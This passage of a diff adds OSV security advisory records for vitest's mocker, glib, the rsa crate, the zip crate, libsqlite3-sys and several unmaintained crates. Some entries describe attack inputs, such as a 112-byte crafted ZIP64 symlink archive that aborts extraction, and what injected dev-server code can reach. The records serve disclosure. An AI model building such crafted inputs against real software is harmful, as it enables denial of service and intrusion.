dev-server origin: reading source through the dev server, reading that origin's storage and cookies, driving further same-origin requests, and persisting across reloads while the mock stays registered. Nothing is written to disk, so it leaves no trace in the repository. Impacts developers who use the public `mockerPlugin()`/`interceptorPlugin()` API documented in `packages/mocker/EXPORTS.md`. Node runs do not register these handlers. Development-only \u2014 `configureServer` does not run for `vite build` or `vite preview`.\n\n### Credits\n\n- Thai Son Dinh from VinSOC Labs (R&D)\n\nDisclosure per CONTRIBUTING.md: the analysis and proof of concept were assisted by Claude (Claude Code). The findings were reviewed by the reporter above, who is submitting this report.",
+    "severity": [
+      {
+        "type": "CVSS_V3",
+        "score": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:C/C:L/I:L/A:N"
+      }
+    ],
+    "database_specific": {
+      "github_reviewed": true,
+      "github_reviewed_at": "2026-10-21T19:54:26Z",
+      "nvd_published_at": "2026-10-20T16:17:05Z",
+      "cwe_ids": [
+        "CWE-116",
+        "CWE-306",
+        "CWE-94"
+      ],
+      "severity": "MODERATE"
+    },
+    "affected": [
+      {
+        "package": {
+          "name": "@vitest/mocker",
+          "ecosystem": "npm",
+          "purl": "pkg:npm/%40vitest/mocker"
+        },
+        "ranges": [
+          {
+            "type": "SEMVER",
+            "events": [
+              {
+                "introduced": "2.1.0-beta.7"
+              },
+              {
+                "fixed": "4.1.12"
+              }
+            ]
+          }
+        ],
+        "database_specific": {
+          "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-qxg6-89mg-rqv8/GHSA-qxg6-89mg-rqv8.json"
+        }
+      },
+      {
+        "package": {
+          "name": "@vitest/mocker",
+          "ecosystem": "npm",
+          "purl": "pkg:npm/%40vitest/mocker"
+        },
+        "ranges": [
+          {
+            "type": "SEMVER",
+            "events": [
+              {
+                "introduced": "5.0.0-beta.1"
+              },
+              {
+                "fixed": "5.0.3"
+              }
+            ]
+          }
+        ],
+        "database_specific": {
+          "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-qxg6-89mg-rqv8/GHSA-qxg6-89mg-rqv8.json"
+        }
+      }
+    ],
+    "references": [
+      {
+        "type": "WEB",
+        "url": "https://github.com/vitest-dev/vitest/security/advisories/GHSA-qxg6-89mg-rqv8"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-112949"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/vitest-dev/vitest/commit/15cc006aa9f8683dc5f7e895d011fa7dc751ce35"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/vitest-dev/vitest/commit/b825313243dc55757e8d7c0f9e7a792135e13473"
+      },
+      {
+        "type": "PACKAGE",
+        "url": "https://github.com/vitest-dev/vitest"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/vitest-dev/vitest/releases/tag/v4.1.12"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/vitest-dev/vitest/releases/tag/v5.0.3"
+      }
+    ]
+  },
+  {
+    "id": "GHSA-wrw7-89jp-8q8g",
+    "summary": "Unsoundness in `Iterator` and `DoubleEndedIterator` impls for `glib::VariantStrIter`",
+    "details": "The `VariantStrIter::impl_get` function (called internally by implementations of the `Iterator` and `DoubleEndedIterator` traits for this type) was unsound, resulting in undefined behaviour.\n\nAn immutable reference `&p` to a `*mut libc::c_char` pointer initialized to `NULL` was passed as an argument to a C function that that mutates the pointer behind `&p` in-place (i.e. as an out-argument), which was unsound. After changes in recent versions of the Rust compiler, these unsound writes through `&p` now seem to be completely disregarded when building the `glib` crate with optimizations.\n\nThis subsequently caused all calls of `VariantStrIter::impl_get` to violate the safety requirements of the `std::ffi::CStr::from_ptr` function - which requires its argument to be a valid pointer to a C-style string - resulting in crashes due to `NULL` pointer dereferences.\n\nThis was fixed by passing the out-argument pointer explitly as `&mut p` instead of `&p`.\n\nThis issue has been present since this code was initially added in `glib` v0.15.0. The mismatch in mutability was likely missed (and not raised as an error by the compiler) because the C function wrapped by `VariantStrIter::impl_get` is variadic (`glib_sys::g_variant_get_child`), and the pointer in question is one of the variadic arguments.\n\n",
+    "severity": [
+      {
+        "type": "CVSS_V4",
+        "score": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:L/VA:N/SC:N/SI:N/SA:N"
+      }
+    ],
+    "database_specific": {
+      "cwe_ids": [],
+      "severity": "MODERATE",
+      "github_reviewed": true,
+      "github_reviewed_at": "2024-12-23T20:19:24Z",
+      "nvd_published_at": null
+    },
+    "affected": [
+      {
+        "package": {
+          "name": "glib",
+          "ecosystem": "crates.io",
+          "purl": "pkg:cargo/glib"
+        },
+        "ranges": [
+          {
+            "type": "SEMVER",
+            "events": [
+              {
+                "introduced": "0.15.0"
+              },
+              {
+                "fixed": "0.20.0"
+              }
+            ]
+          }
+        ],
+        "database_specific": {
+          "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2024/12/GHSA-wrw7-89jp-8q8g/GHSA-wrw7-89jp-8q8g.json"
+        }
+      }
+    ],
+    "references": [
+      {
+        "type": "WEB",
+        "url": "https://github.com/gtk-rs/gtk-rs-core/pull/1343"
+      },
+      {
+        "type": "PACKAGE",
+        "url": "https://github.com/gtk-rs/gtk-rs-core"
+      },
+      {
+        "type": "WEB",
+        "url": "https://rustsec.org/advisories/RUSTSEC-2024-0429.html"
+      }
+    ]
+  },
+  {
+    "id": "RUSTSEC-2023-0071",
+    "summary": "Marvin Attack: potential key recovery through timing sidechannels",
+    "details": "### Impact\nDue to a non-constant-time implementation, information about the private key is leaked through timing information which is observable over the network. An attacker may be able to use that information to recover the key.\n\n### Patches\nThe `rsa` v0.10 series includes a migration to `crypto-bigint` and constant-time mitigations recommended in `draft-irtf-cfrg-rsa-guidance`. Upgrading to this release should resolve all known constant-time issues.\n\n### References\nThis vulnerability was discovered as part of the \"[Marvin Attack]\", which revealed several implementations of RSA including OpenSSL had not properly mitigated timing sidechannel attacks.\n\n[Marvin Attack]: https://people.redhat.com/~hkario/marvin/",
+    "severity": [
+      {
+        "type": "CVSS_V3",
+        "score": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:N/A:N"
+      }
+    ],
+    "database_specific": {
+      "license": "CC0-1.0"
+    },
+    "affected": [
+      {
+        "package": {
+          "name": "rsa",
+          "ecosystem": "crates.io",
+          "purl": "pkg:cargo/rsa"
+        },
+        "ranges": [
+          {
+            "type": "SEMVER",
+            "events": [
+              {
+                "introduced": "0.0.0-0"
+              },
+              {
+                "fixed": "0.10.0"
+              }
+            ]
+          }
+        ],
+        "ecosystem_specific": {
+          "affects": {
+            "arch": [],
+            "os": [],
+            "functions": []
+          },
+          "affected_functions": null
+        },
+        "database_specific": {
+          "cvss": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:N/A:N",
+          "informational": null,
+          "categories": [
+            "crypto-failure"
+          ],
+          "source": "https://github.com/rustsec/advisory-db/blob/osv/crates/RUSTSEC-2023-0071.json"
+        }
+      }
+    ],
+    "references": [
+      {
+        "type": "PACKAGE",
+        "url": "https://crates.io/crates/rsa"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://rustsec.org/advisories/RUSTSEC-2023-0071.html"
+      },
+      {
+        "type": "REPORT",
+        "url": "https://github.com/RustCrypto/RSA/issues/626"
+      },
+      {
+        "type": "REPORT",
+        "url": "https://github.com/RustCrypto/RSA/issues/19#issuecomment-1822995643"
+      },
+      {
+        "type": "WEB",
+        "url": "https://people.redhat.com/~hkario/marvin/"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/RustCrypto/RSA/pull/394"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/RustCrypto/RSA/pull/680"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/RustCrypto/RSA/pull/702"
+      }
+    ]
+  },
+  {
+    "id": "RUSTSEC-2024-0370",
+    "summary": "proc-macro-error is unmaintained",
+    "details": "proc-macro-error's maintainer seems to be unreachable, with no commits for 2 years, no releases pushed for 4 years, and no activity on the GitLab repo or response to email.\n\nproc-macro-error also depends on `syn 1.x`, which may be bringing duplicate dependencies into dependant build trees.\n\n## Possible Alternative(s)\n\n- [manyhow](https://crates.io/crates/manyhow)\n- [proc-macro2-diagnostics](https://github.com/SergioBenitez/proc-macro2-diagnostics)",
+    "severity": null,
+    "database_specific": {
+      "license": "CC0-1.0"
+    },
+    "affected": [
+      {
+        "package": {
+          "name": "proc-macro-error",
+          "ecosystem": "crates.io",
+          "purl": "pkg:cargo/proc-macro-error"
+        },
+        "ranges": [
+          {
+            "type": "SEMVER",
+            "events": [
+              {
+                "introduced": "0.0.0-0"
+              }
+            ]
+          }
+        ],
+        "ecosystem_specific": {
+          "affects": {
+            "functions": [],
+            "arch": [],
+            "os": []
+          },
+          "affected_functions": null
+        },
+        "database_specific": {
+          "cvss": null,
+          "informational": "unmaintained",
+          "source": "https://github.com/rustsec/advisory-db/blob/osv/crates/RUSTSEC-2024-0370.json",
+          "categories": []
+        }
+      }
+    ],
+    "references": [
+      {
+        "type": "PACKAGE",
+        "url": "https://crates.io/crates/proc-macro-error"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://rustsec.org/advisories/RUSTSEC-2024-0370.html"
+      },
+      {
+        "type": "REPORT",
+        "url": "https://gitlab.com/CreepySkeleton/proc-macro-error/-/issues/20"
+      }
+    ]
+  },
+  {
+    "id": "RUSTSEC-2024-0429",
+    "summary": "Unsoundness in `Iterator` and `DoubleEndedIterator` impls for `glib::VariantStrIter`",
+    "details": "The `VariantStrIter::impl_get` function (called internally by implementations of the `Iterator` and `DoubleEndedIterator` traits for this type) was unsound, resulting in undefined behaviour.\n\nAn immutable reference `&p` to a `*mut libc::c_char` pointer initialized to `NULL` was passed as an argument to a C function that that mutates the pointer behind `&p` in-place (i.e. as an out-argument), which was unsound. After changes in recent versions of the Rust compiler, these unsound writes through `&p` now seem to be completely disregarded when building the `glib` crate with optimizations.\n\nThis subsequently caused all calls of `VariantStrIter::impl_get` to violate the safety requirements of the `std::ffi::CStr::from_ptr` function - which requires its argument to be a valid pointer to a C-style string - resulting in crashes due to `NULL` pointer dereferences.\n\nThis was fixed by passing the out-argument pointer explitly as `&mut p` instead of `&p`.\n\nThis issue has been present since this code was initially added in `glib` v0.15.0. The mismatch in mutability was likely missed (and not raised as an error by the compiler) because the C function wrapped by `VariantStrIter::impl_get` is variadic (`glib_sys::g_variant_get_child`), and the pointer in question is one of the variadic arguments.",
+    "severity": null,
+    "database_specific": {
+      "license": "CC0-1.0"
+    },
+    "affected": [
+      {
+        "package": {
+          "name": "glib",
+          "ecosystem": "crates.io",
+          "purl": "pkg:cargo/glib"
+        },
+        "ranges": [
+          {
+            "type": "SEMVER",
+            "events": [
+              {
+                "introduced": "0.15.0"
+              },
+              {
+                "fixed": "0.20.0"
+              }
+            ]
+          }
+        ],
+        "ecosystem_specific": {
+          "affected_functions": null,
+          "affects": {
+            "os": [],
+            "arch": [],
+            "functions": [
+              "glib::VariantStrIter::last",
+              "glib::VariantStrIter::next",
+              "glib::VariantStrIter::next_back",
+              "glib::VariantStrIter::nth",
+              "glib::VariantStrIter::nth_back"
+            ]
+          }
+        },
+        "database_specific": {
+          "categories": [],
+          "cvss": null,
+          "informational": "unsound",
+          "source": "https://github.com/rustsec/advisory-db/blob/osv/crates/RUSTSEC-2024-0429.json"
+        }
+      }
+    ],
+    "references": [
+      {
+        "type": "PACKAGE",
+        "url": "https://crates.io/crates/glib"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://rustsec.org/advisories/RUSTSEC-2024-0429.html"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/gtk-rs/gtk-rs-core/pull/1343"
+      }
+    ]
+  },
+  {
+    "id": "RUSTSEC-2026-0192",
+    "summary": "`ttf-parser` is unmaintained",
+    "details": "The author of `ttf-parser` has stated that the crate is unmaintained and will not receive further fixes (see the referenced issue).\n\n## Alternative(s)\n\n- [`skrifa`](https://crates.io/crates/skrifa), an actively maintained TrueType and OpenType font parsing crate, part of the Google Fonts \"oxidize\" (`fontations`) project.",
+    "severity": null,
+    "database_specific": {
+      "license": "CC0-1.0"
+    },
+    "affected": [
+      {
+        "package": {
+          "name": "ttf-parser",
+          "ecosystem": "crates.io",
+          "purl": "pkg:cargo/ttf-parser"
+        },
+        "ranges": [
+          {
+            "type": "SEMVER",
+            "events": [
+              {
+                "introduced": "0.0.0-0"
+              }
+            ]
+          }
+        ],
+        "ecosystem_specific": {
+          "affected_functions": null,
+          "affects": {
+            "os": [],
+            "functions": [],
+            "arch": []
+          }
+        },
+        "database_specific": {
+          "categories": [],
+          "cvss": null,
+          "informational": "unmaintained",
+          "source": "https://github.com/rustsec/advisory-db/blob/osv/crates/RUSTSEC-2026-0192.json"
+        }
+      }
+    ],
+    "references": [
+      {
+        "type": "PACKAGE",
+        "url": "https://crates.io/crates/ttf-parser"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://rustsec.org/advisories/RUSTSEC-2026-0192.html"
+      },
+      {
+        "type": "REPORT",
+        "url": "https://github.com/harfbuzz/ttf-parser/issues/217"
+      }
+    ]
+  },
+  {
+    "id": "RUSTSEC-2026-0206",
+    "summary": "`rustybuzz` is unmaintained",
+    "details": "The current maintainer of `rustybuzz` has stated that the crate is unmaintained and will not receive further fixes or updates (see the referenced issue).\n\n## Alternative(s)\n\n- [`harfrust`](https://github.com/harfbuzz/harfrust), an actively maintained and updated alternative which is part of the Harfbuzz project.",
+    "severity": null,
+    "database_specific": {
+      "license": "CC0-1.0"
+    },
+    "affected": [
+      {
+        "package": {
+          "name": "rustybuzz",
+          "ecosystem": "crates.io",
+          "purl": "pkg:cargo/rustybuzz"
+        },
+        "ranges": [
+          {
+            "type": "SEMVER",
+            "events": [
+              {
+                "introduced": "0.0.0-0"
+              }
+            ]
+          }
+        ],
+        "ecosystem_specific": {
+          "affects": {
+            "arch": [],
+            "os": [],
+            "functions": []
+          },
+          "affected_functions": null
+        },
+        "database_specific": {
+          "cvss": null,
+          "informational": "unmaintained",
+          "categories": [],
+          "source": "https://github.com/rustsec/advisory-db/blob/osv/crates/RUSTSEC-2026-0206.json"
+        }
+      }
+    ],
+    "references": [
+      {
+        "type": "PACKAGE",
+        "url": "https://crates.io/crates/rustybuzz"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://rustsec.org/advisories/RUSTSEC-2026-0206.html"
+      },
+      {
+        "type": "REPORT",
+        "url": "https://github.com/harfbuzz/rustybuzz/issues/166"
+      }
+    ]
+  },
+  {
+    "id": "RUSTSEC-2026-0367",
+    "summary": " Insecure Preservation of SUID/SGID Bits during ZIP Extraction Leading to Potential Privilege Escalation",
+    "details": "The `zip` crate preserves privileged Unix permission bits (SUID, SGID, and sticky bits) from ZIP `external_attributes` during extraction, instead of masking them to safe permission bits. If a privileged process (for example, `root` in an installer, CI/CD pipeline, or container build) extracts an attacker-controlled ZIP archive using `ZipArchive::extract()` or the stream extraction API, files can be created as setuid-root or setgid. This behavior allows the creation of SUID/SGID files during extraction, which can lead to local privilege escalation depending on the execution environment.\n\nFor further details see: https://github.com/zip-rs/zip2/security/advisories/GHSA-vv5m-jxxh-4627",
+    "severity": [
+      {
+        "type": "CVSS_V3",
+        "score": "CVSS:3.1/AV:L/AC:L/PR:L/UI:R/S:U/C:H/I:H/A:H"
+      }
+    ],
+    "database_specific": {
+      "license": "CC0-1.0"
+    },
+    "affected": [
+      {
+        "package": {
+          "name": "zip",
+          "ecosystem": "crates.io",
+          "purl": "pkg:cargo/zip"
+        },
+        "ranges": [
+          {
+            "type": "SEMVER",
+            "events": [
+              {
+                "introduced": "0.0.0-0"
+              },
+              {
+                "fixed": "9.0.0"
+              }
+            ]
+          }
+        ],
+        "ecosystem_specific": {
+          "affects": {
+            "functions": [],
+            "arch": [],
+            "os": []
+          },
+          "affected_functions": null
+        },
+        "database_specific": {
+          "categories": [
+            "privilege-escalation"
+          ],
+          "cvss": "CVSS:3.1/AV:L/AC:L/PR:L/UI:R/S:U/C:H/I:H/A:H",
+          "informational": null,
+          "source": "https://github.com/rustsec/advisory-db/blob/osv/crates/RUSTSEC-2026-0367.json"
+        }
+      }
+    ],
+    "references": [
+      {
+        "type": "PACKAGE",
+        "url": "https://crates.io/crates/zip"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://rustsec.org/advisories/RUSTSEC-2026-0367.html"
+      }
+    ]
+  },
+  {
+    "id": "RUSTSEC-2026-0368",
+    "summary": "zip: `ZipArchive::extract` creates symbolic links whose attacker-controlled targets are outside the destination directory",
+    "details": "In `zip` 9.0.0-pre2, `ZipArchive::extract` creates a symbolic link from an archive entry after validating only the output entry path. The link target bytes are passed directly to the platform symlink API, so a malicious archive can create an entry inside the destination that resolves to an attacker-chosen path outside it. This behavior was verified on macOS and Linux. On either platform, a subsequent application read or write through that extracted entry accesses the external target with the extracting process's permissions.\n\nFor further details see: https://github.com/zip-rs/zip2/security/advisories/GHSA-4v9h-p7m9-rh26",
+    "severity": null,
+    "database_specific": {
+      "license": "CC0-1.0"
+    },
+    "affected": [
+      {
+        "package": {
+          "name": "zip",
+          "ecosystem": "crates.io",
+          "purl": "pkg:cargo/zip"
+        },
+        "ranges": [
+          {
+            "type": "SEMVER",
+            "events": [
+              {
+                "introduced": "0.0.0-0"
+              },
+              {
+                "fixed": "9.0.0"
+              }
+            ]
+          }
+        ],
+        "ecosystem_specific": {
+          "affects": {
+            "functions": [],
+            "arch": [],
+            "os": []
+          },
+          "affected_functions": null
+        },
+        "database_specific": {
+          "informational": null,
+          "source": "https://github.com/rustsec/advisory-db/blob/osv/crates/RUSTSEC-2026-0368.json",
+          "categories": [
+            "privilege-escalation"
+          ],
+          "cvss": null
+        }
+      }
+    ],
+    "references": [
+      {
+        "type": "PACKAGE",
+        "url": "https://crates.io/crates/zip"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://rustsec.org/advisories/RUSTSEC-2026-0368.html"
+      }
+    ]
+  },
+  {
+    "id": "RUSTSEC-2026-0369",
+    "summary": "ZipStreamReader::extract() and ZipArchive::extract() apply Unix permissions through symlinks without confining the target",
+    "details": "`ZipStreamReader::extract()` applies Unix permissions through extracted symlinks without validating the symlink target stays within the destination\n\nFor further details see: https://github.com/zip-rs/zip2/security/advisories/GHSA-4684-h2q9-2vcp",
+    "severity": [
+      {
+        "type": "CVSS_V3",
+        "score": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:H/A:H"
+      }
+    ],
+    "database_specific": {
+      "license": "CC0-1.0"
+    },
+    "affected": [
+      {
+        "package": {
+          "name": "zip",
+          "ecosystem": "crates.io",
+          "purl": "pkg:cargo/zip"
+        },
+        "ranges": [
+          {
+            "type": "SEMVER",
+            "events": [
+              {
+                "introduced": "0.0.0-0"
+              },
+              {
+                "fixed": "9.0.0"
+              }
+            ]
+          }
+        ],
+        "ecosystem_specific": {
+          "affects": {
+            "arch": [],
+            "os": [],
+            "functions": []
+          },
+          "affected_functions": null
+        },
+        "database_specific": {
+          "source": "https://github.com/rustsec/advisory-db/blob/osv/crates/RUSTSEC-2026-0369.json",
+          "categories": [
+            "privilege-escalation"
+          ],
+          "cvss": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:H/A:H",
+          "informational": null
+        }
+      }
+    ],
+    "references": [
+      {
+        "type": "PACKAGE",
+        "url": "https://crates.io/crates/zip"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://rustsec.org/advisories/RUSTSEC-2026-0369.html"
+      }
+    ]
+  },
+  {
+    "id": "RUSTSEC-2026-0370",
+    "summary": "`zvariant` is unmaintained",
+    "details": "The `zvariant` crate is no longer maintained as a standalone crate.\n\nIt has been merged into [`zbus`](https://crates.io/crates/zbus) starting with version `6.0.0`, as its `wire` module.\n\nUsers should migrate to [`zbus`](https://crates.io/crates/zbus), with its default features disabled if they only need the D-Bus wire format. Users of the GVariant format should migrate to [`zgvariant`](https://crates.io/crates/zgvariant).",
+    "severity": null,
+    "database_specific": {
+      "license": "CC0-1.0"
+    },
+    "affected": [
+      {
+        "package": {
+          "name": "zvariant",
+          "ecosystem": "crates.io",
+          "purl": "pkg:cargo/zvariant"
+        },
+        "ranges": [
+          {
+            "type": "SEMVER",
+            "events": [
+              {
+                "introduced": "0.0.0-0"
+              }
+            ]
+          }
+        ],
+        "ecosystem_specific": {
+          "affected_functions": null,
+          "affects": {
+            "arch": [],
+            "os": [],
+            "functions": []
+          }
+        },
+        "database_specific": {
+          "cvss": null,
+          "informational": "unmaintained",
+          "categories": [],
+          "source": "https://github.com/rustsec/advisory-db/blob/osv/crates/RUSTSEC-2026-0370.json"
+        }
+      }
+    ],
+    "references": [
+      {
+        "type": "PACKAGE",
+        "url": "https://crates.io/crates/zvariant"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://rustsec.org/advisories/RUSTSEC-2026-0370.html"
+      },
+      {
+        "type": "REPORT",
+        "url": "https://github.com/z-galaxy/zbus/issues/2043"
+      }
+    ]
+  },
+  {
+    "id": "RUSTSEC-2026-0371",
+    "summary": "`zbus_names` is unmaintained",
+    "details": "The `zbus_names` crate is no longer maintained as a standalone crate.\n\nIt has been merged into [`zbus`](https://crates.io/crates/zbus) starting with version `6.0.0`, as its `names` module.\n\nUsers should migrate to [`zbus`](https://crates.io/crates/zbus), with its default features disabled if they only need the D-Bus name types.",
+    "severity": null,
+    "database_specific": {
+      "license": "CC0-1.0"
+    },
+    "affected": [
+      {
+        "package": {
+          "name": "zbus_names",
+          "ecosystem": "crates.io",
+          "purl": "pkg:cargo/zbus_names"
+        },
+        "ranges": [
+          {
+            "type": "SEMVER",
+            "events": [
+              {
+                "introduced": "0.0.0-0"
+              }
+            ]
+          }
+        ],
+        "ecosystem_specific": {
+          "affected_functions": null,
+          "affects": {
+            "functions": [],
+            "arch": [],
+            "os": []
+          }
+        },
+        "database_specific": {
+          "categories": [],
+          "cvss": null,
+          "informational": "unmaintained",
+          "source": "https://github.com/rustsec/advisory-db/blob/osv/crates/RUSTSEC-2026-0371.json"
+        }
+      }
+    ],
+    "references": [
+      {
+        "type": "PACKAGE",
+        "url": "https://crates.io/crates/zbus_names"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://rustsec.org/advisories/RUSTSEC-2026-0371.html"
+      },
+      {
+        "type": "REPORT",
+        "url": "https://github.com/z-galaxy/zbus/issues/2043"
+      }
+    ]
+  },
+  {
+    "id": "RUSTSEC-2026-0372",
+    "summary": "`zvariant_derive` is unmaintained",
+    "details": "The `zvariant_derive` crate is no longer maintained as a standalone crate.\n\nIts derive macros are provided by [`zbus`](https://crates.io/crates/zbus) starting with version `6.0.0`.\n\nUsers should migrate to [`zbus`](https://crates.io/crates/zbus), with its default features disabled if they only need the D-Bus wire format.",
+    "severity": null,
+    "database_specific": {
+      "license": "CC0-1.0"
+    },
+    "affected": [
+      {
+        "package": {
+          "name": "zvariant_derive",
+          "ecosystem": "crates.io",
+          "purl": "pkg:cargo/zvariant_derive"
+        },
+        "ranges": [
+          {
+            "type": "SEMVER",
+            "events": [
+              {
+                "introduced": "0.0.0-0"
+              }
+            ]
+          }
+        ],
+        "ecosystem_specific": {
+          "affects": {
+            "functions": [],
+            "arch": [],
+            "os": []
+          },
+          "affected_functions": null
+        },
+        "database_specific": {
+          "informational": "unmaintained",
+          "categories": [],
+          "cvss": null,
+          "source": "https://github.com/rustsec/advisory-db/blob/osv/crates/RUSTSEC-2026-0372.json"
+        }
+      }
+    ],
+    "references": [
+      {
+        "type": "PACKAGE",
+        "url": "https://crates.io/crates/zvariant_derive"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://rustsec.org/advisories/RUSTSEC-2026-0372.html"
+      },
+      {
+        "type": "REPORT",
+        "url": "https://github.com/z-galaxy/zbus/issues/2043"
+      }
+    ]
+  },
+  {
+    "id": "RUSTSEC-2026-0429",
+    "summary": "zip: `ZipArchive::extract` aborts the process on a symlink entry with a large declared size",
+    "details": "`ZipArchive::extract()` sizes the symlink-target buffer from the uncompressed\nsize declared in the central directory record, before reading a single byte of\nentry data:\n\n```rust\nlet mut target = Vec::with_capacity(file.size() as usize);\n```\n\nBoth inputs are attacker-controlled. `ZipFile::size()` returns\n`uncompressed_size` verbatim from the central directory, widened to a full `u64`\nby a ZIP64 extended-information extra field, and is never cross-checked against\nthe compressed size, the remaining archive length, or any platform-appropriate\nbound for a symlink target. `ZipFile::is_symlink()` is decided entirely by the\n`S_IFLNK` bit of the external-attributes field.\n\n`Vec::with_capacity()` is infallible: when the reservation is refused it calls\n`handle_alloc_error()` and aborts the process. This is not a Rust panic. It is\nnot caught by `catch_unwind()`, is unaffected by `panic = \"unwind\"`, and is not\ncontained by running the call on a worker thread.\n\nA 112-byte archive is sufficient. One `Stored` entry flagged `S_IFLNK` with a\nZIP64 field declaring `uncompressed_size = 2^62` and a zero-byte payload makes\n`extract()` fail with:\n\n```\nmemory allocation of 4611686018427387904 bytes failed\nAborted (core dumped)          # exit 134\n```\n\nThe declared value only needs to exceed the host's address space, not its RAM:\n`Vec::with_capacity()` maps address space without touching pages, so resident\nmemory stays flat and the abort happens on the refused reservation itself. Under\na `ulimit -v` cap or a memory-constrained container the threshold drops far\nenough that a plain 32-bit `uncompressed_size` with no ZIP64 field suffices.\n\nApplications that extract archives from untrusted input are affected on Unix and\nWindows targets with default features and no special configuration: upload\nhandling, mail-attachment processing, package and artefact ingestion, backup\nrestore and container-image layer extraction. No confidentiality or integrity\nproperty is affected: there is no memory unsafety, no out-of-bounds access, no\ndisclosure and no data corruption.\n\nThe fix landed in [zip-rs/zip2#984](https://github.com/zip-rs/zip2/pull/984) and\nshipped in 9.0.0.\n\nFor further details see: https://github.com/zip-rs/zip2/security/advisories/GHSA-q7v9-x93c-xqv3",
+    "severity": [
+      {
+        "type": "CVSS_V3",
+        "score": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H"
+      }
+    ],
+    "database_specific": {
+      "license": "CC0-1.0"
+    },
+    "affected": [
+      {
+        "package": {
+          "name": "zip",
+          "ecosystem": "crates.io",
+          "purl": "pkg:cargo/zip"
+        },
+        "ranges": [
+          {
+            "type": "SEMVER",
+            "events": [
+              {
+                "introduced": "0.0.0-0"
+              },
+              {
+                "fixed": "9.0.0"
+              }
+            ]
+          }
+        ],
+        "ecosystem_specific": {
+          "affected_functions": null,
+          "affects": {
+            "arch": [],
+            "os": [],
+            "functions": []
+          }
+        },
+        "database_specific": {
+          "categories": [
+            "denial-of-service"
+          ],
+          "cvss": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+          "informational": null,
+          "source": "https://github.com/rustsec/advisory-db/blob/osv/crates/RUSTSEC-2026-0429.json"
+        }
+      }
+    ],
+    "references": [
+      {
+        "type": "PACKAGE",
+        "url": "https://crates.io/crates/zip"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://rustsec.org/advisories/RUSTSEC-2026-0429.html"
+      }
+    ]
+  },
+  {
+    "id": "RUSTSEC-2026-0459",
+    "summary": "`libsqlite3-sys` via C SQLite CVE-2026-119375",
+    "details": "SQLite versions before 3.54.0 can return uninitialized page-cache memory when a process opens a database file together with a sibling write-ahead-log (`-wal`) file whose page size differs from the database's. A crafted pair of files can make ordinary queries return stale bytes from the process's memory. The attack vector is local and needs the victim to open the files.\n\nAs `libsqlite3-sys` bundles SQLite when it is built from its bundled source (the `bundled` feature, which `rusqlite`'s `bundled` feature enables), it is susceptible to the vulnerability. The releases `0.6.0` to `0.38.2` bundle SQLite `3.13.0` to `3.53.2` and are affected; the earlier releases contain no SQLite source. `libsqlite3-sys` was updated to bundle the patched version of SQLite in `0.39.0` (SQLite `3.54.0`) and `0.39.1` (SQLite `3.54.1`), released with [`rusqlite` 0.41](https://github.com/rusqlite/rusqlite/releases/tag/v0.41.0). `libsqlite3-sys` `0.39` declares Rust 1.88 and `rusqlite` `0.41` declares Rust 1.89.\n\nOnly a process that opens a database file, with its `-wal`, that a less trusted party could have written is exposed. A build that links a system SQLite instead of the bundled source is not affected by the copy in this crate; its exposure is that of the system library's version. The `bundled-sqlcipher` feature builds SQLCipher instead of SQLite; in `0.39.0` and `0.39.1` it depends on `sqlcipher-src =419.0.6`, which bundles SQLite `3.53.4` and is affected.",
+    "severity": [
+      {
+        "type": "CVSS_V4",
+        "score": "CVSS:4.0/AV:L/AC:L/AT:N/PR:N/UI:P/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N"
+      }
+    ],
+    "database_specific": {
+      "license": "CC0-1.0"
+    },
+    "affected": [
+      {
+        "package": {
+          "name": "libsqlite3-sys",
+          "ecosystem": "crates.io",
+          "purl": "pkg:cargo/libsqlite3-sys"
+        },
+        "ranges": [
+          {
+            "type": "SEMVER",
+            "events": [
+              {
+                "introduced": "0.6.0"
+              },
+              {
+                "fixed": "0.39.0"
+              }
+            ]
+          }
+        ],
+        "ecosystem_specific": {
+          "affects": {
+            "functions": [],
+            "arch": [],
+            "os": []
+          },
+          "affected_functions": null
+        },
+        "database_specific": {
+          "categories": [
+            "memory-exposure"
+          ],
+          "source": "https://github.com/rustsec/advisory-db/blob/osv/crates/RUSTSEC-2026-0459.json",
+          "cvss": "CVSS:4.0/AV:L/AC:L/AT:N/PR:N/UI:P/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N",
+          "informational": null
+        }
+      }
+    ],
+    "references": [
+      {
+        "type": "PACKAGE",
+        "url": "https://crates.io/crates/libsqlite3-sys"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://rustsec.org/advisories/RUSTSEC-2026-0459.html"
